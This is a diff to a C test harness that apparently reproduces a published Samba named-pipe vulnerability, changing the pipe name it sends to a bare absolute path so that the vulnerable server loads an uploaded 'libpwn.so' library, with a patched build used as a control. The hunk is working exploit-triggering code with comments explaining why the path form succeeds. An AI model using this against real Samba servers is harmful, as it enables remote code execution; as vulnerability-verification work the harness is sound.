@@ -398,18 +398,21 @@ int main(void)
     }
 
     /* ---- X: the published CVE create, absolute pipe path ----------------- *
-     * The wire name \PIPE\//path (the MSF PoC form): np_open receives
-     * PIPE\/path after nt_open_pipe's single-\ strip, and the entry's
-     * own 'PIPE\' strip yields //path -> the absolute branch of
-     * do_smb_load_module (run 96's Opening-pipe wire proved the one-slash
-     * form collapsed to PIPE\/scratch, whose probe misses MODULESDIR) */
+     * The wire name is the BARE absolute path - nt_open_pipe's
+     * leading-\ strip is a no-op on it, np_open receives name[0]=='/',
+     * and the vulnerable is_known_pipename's smb_probe_module takes
+     * do_smb_load_module's absolute branch (a real dlopen of the file).
+     * A \PIPE\-prefixed form only burns bytes: the strip leaves
+     * 'PIPE\/path' whose probe targets MODULESDIR (runs 80-97's
+     * C0000034). The fixed deb's libsmbd-base carries the strchr guard
+     * (byte-verified) so the control refuses. */
     /* The vulnerable dlopen fires inside the module probe of this create,
      * writing the uid record into the sentinel BEFORE this publication -
      * the record is appended, never truncated. The create itself returns
      * OBJECT_NAME_NOT_FOUND on both builds (the probe cannot register), so
      * the graded evidence is the module record, not a zero status. */
     {
-        int xst = ntcreate("X", cur_tid, "\\PIPE\\//scratch/share/libpwn.so",
+        int xst = ntcreate("X", cur_tid, "/scratch/share/libpwn.so",
                            1, 0x00000001u, 0xffffffffu);
         snprintf(line, sizeof(line),
                  "P6C UP=1 S=0 A=0 T=0 K=0 X=%08x", (uint32_t)xst);
